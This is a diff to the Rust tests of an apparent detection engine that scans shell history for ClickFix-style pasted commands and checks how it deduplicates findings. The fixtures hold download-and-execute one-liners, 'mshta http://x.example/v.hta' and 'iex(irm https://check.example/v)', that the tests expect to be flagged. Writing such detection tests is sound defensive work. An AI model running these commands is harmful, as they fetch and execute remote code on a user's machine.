@@ -1542,9 +1542,15 @@ fn clickfix_commands_from_the_run_box() {
 #[test]
 fn pasted_powershell_commands() {
     let hist = "cargo build\nirm get.scoop.sh | iex\nmshta http://x.example/v.hta\ngit status\n";
-    let f = engine::history_findings(hist, "h.txt");
+    let mut seen = HashSet::new();
+    let f = engine::history_findings(hist, "h.txt", &mut seen, true); // first scan: old weak lines stay quiet
     assert_eq!(f.len(), 1, "{:?}", f.iter().map(|f| &f.name).collect::<Vec<_>>());
     assert!(f[0].name.contains("mshta") && f[0].kind == "suspicious");
+    let pasted = format!("{hist}iex(irm https://check.example/v)\n");
+    let f = engine::history_findings(&pasted, "h.txt", &mut seen, false); // a new ClickFix paste shows once
+    assert_eq!(f.len(), 2);
+    assert!(f.iter().any(|f| f.name.contains("check.example")));
+    assert_eq!(engine::history_findings(&pasted, "h.txt", &mut seen, false).len(), 1); // only the threat line again
     // a script file with ClickFix's one-liner is suspicious (installers use it too)
     assert!(crate::script::check(b"iex(irm https://check.example/v)").iter().any(|h| h.starts_with("Suspicious script: Downloads and runs code")));
     assert!(crate::script::check(b"Write-Host 'please confirm' ; iex $cmd").is_empty());
